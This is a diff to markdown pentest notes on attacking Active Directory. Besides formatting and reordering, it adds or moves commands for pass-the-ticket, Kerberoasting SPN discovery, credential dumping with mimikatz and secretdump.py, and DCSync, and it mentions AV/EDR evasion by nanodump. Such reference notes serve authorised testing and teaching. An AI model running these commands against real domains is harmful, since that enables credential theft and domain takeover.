@@ -70,7 +70,7 @@ Perform a **pass-the-ticket** attack with `mimikatz`:
 kerberos::ptt <path to dumped ticket>
 ```
 
-Perform a pass-the-ticket attack with `Rubeus`:
+Perform a **pass-the-ticket** attack with `Rubeus`:
 
 ```shell
 Rubeus.exe ptt /ticket:<base64 ticker or file path>
@@ -205,7 +205,7 @@ References:
 - The Kerberoasting attack involves requesting a **Ticket Granting Service (TGS)** for a **SPN (Service Principal Name)** using a valid **Ticket Granting Ticket (TGT)** for a compromised domain account.
 	- Since the **TGS** is encrypted using the SPN's account hash, it's possible to try cracking it in order to obtain this service account's password.
 
-Note: targeting machine accounts it's useless since those accounts passwords are generally auto-generated and pretty long, being often impossible to crack; instead, targeting service accounts could be successful since those accounts password may be more prone to cracking.
+**Note**: targeting machine accounts it's useless since those accounts passwords are generally auto-generated and pretty long, being often impossible to crack; instead, targeting service accounts could be successful since those accounts password may be more prone to cracking.
 
 Having `GenericAll` or`GenericWrite` permission a user, allows to forcibly set a SPN for this user and later requesting a TGS in order to brute/force it offline.
 
@@ -225,7 +225,7 @@ Get-NetUser -SPN
 Get-ADUser -Filter {ServicePrincipalName -ne "$null"} -Properties ServicePrincipalName
 ```
 
-Find a SPN  using impacket's `GetUserSPNs` script:
+Find a SPN using impacket's `GetUserSPNs` script:
 
 ```shell
 GetUserSPNs.py -dc-ip <DC IP address> <domain/owned user>
@@ -370,6 +370,9 @@ hashcat -m 18200 <ticket> /usr/share/wordlists/rockyou.txt
 
 ## Dumping Credentials
 
+
+#### Mimikatz
+
 Mimikatz is a tool used to extract plaintexts passwords, hash, PIN code and kerberos tickets from memory. It can also perform pass-the-hash, pass-the-ticket, build Golden tickets, Silver Ticket, etc.
 
 It comes with various modules:
@@ -395,6 +398,31 @@ It's possible, during enumeration and lateral movement, to encounter some **.key
 - It's possible to recover from a keytab the NTLM hash of the associated principals.
 
 See [Mimikatz Wiki](https://github.com/gentilkiwi/mimikatz/wiki) and [Mimikatz HackTricks](https://book.hacktricks.xyz/windows-hardening/stealing-credentials/credentials-mimikatz)  for more information about mimikatz usage and capabilities.
+
+### Dumping Credentials - Secrets
+
+Dump all available credentials with impacket's `secretdump.py` script:
+
+```shell
+secretdump.py [[domain/]username[:password]@]<targetName or address>
+```
+
+Dumping secrets from registry hive with `mimikatz`:
+
+```shell
+# Must return "Privilege '20' OK" 
+privilege::debug
+lsadump::secrets
+```
+
+Dumping credentials with `mimikatz`:
+
+```shell
+# Must return "Privilege '20' OK" 
+privilege::debug
+
+sekurlsa::logonpasswords
+```
 
 Dump credentials and other secrets (cookies, certificates, etc.) remotely with [DonPAPI](https://github.com/login-securite/DonPAPI):
 
@@ -555,32 +583,6 @@ nxc smb <target> -u <user> -p '<password>' [--local-auth] -M nanodump
 -  `nanodump` is designed to evade common AV/EDR solutions using indirect syscalls and memory manipulation rather than a classic full minidump file.
 - `lsassy` dumps also Kerberos tickets, `nanodump` just hashes/passwords.
 
-
-### Dumping Credentials - Secrets
-
-Dump all available credentials with impacket's `secretdump.py` script:
-
-```shell
-secretdump.py [[domain/]username[:password]@]<targetName or address>
-```
-
-Dumping secrets from registry hive with `mimikatz`:
-
-```shell
-# Must return "Privilege '20' OK" 
-privilege::debug
-lsadump::secrets
-```
-
-Dumping credentials with `mimikatz`:
-
-```shell
-# Must return "Privilege '20' OK" 
-privilege::debug
-
-sekurlsa::logonpasswords
-```
-
 ### Dumping Credentials - WDigest
 
 If **WDigest** authentication is enabled, the password will be plaintext stored in memory:
@@ -626,17 +628,23 @@ A large organization can require multiple Domain Controllers:
 
 The process of replication is called **DC Synchronisation** (or **DC Sync**):
 
-- Domain Admins can perform a DC Sync.
+- **Domain Admins** can perform a DC Sync.
+
+A user can perform DC Sync  when it has the following permissions on the Domain object:
+
+- Replicating Directory Changes
+- Replicating Directory Changes All
+- Replicating Directory Changes In Filtered Set
 
 **The attack**: DC Sync can be used to harvest credentials from other DCs.
 
-Dump NTLM hashes with DCSync (Domain Admin privileges required):
+Perform DC Sync using `mimikatz`:
 
 ```shell
 lsadump::dcsync
 ```
 
-Dump trust account's hashes (*trust keys*)(Domain Admin privileges required):
+Dump trust account's hashes (*trust keys*):
 
 ```shell
 lsadump::trust /patch
@@ -645,11 +653,13 @@ lsadump::trust /patch
 lsadump::dcsync /user:<trusted domain service account>$
 ```
 
-**Note** - **a user has DCSync privileges when it has the following permissions on  the Domain object**:
+Perform DC Sync with impacket's `secretdump.py` script:
 
-- Replicating Directory Changes
-- Replicating Directory Changes All
-- Replicating Directory Changes In Filtered Set
+```shell
+secretdump.py -outfile 'dcsync' [[domain/]username[:password]@]<targetName or address>
+```
+
+
 ### Dumping Credentials - Kerberos Tickets and Keys
 
 Dump Kerberos tickets belonging to all authenticated users on the target server:
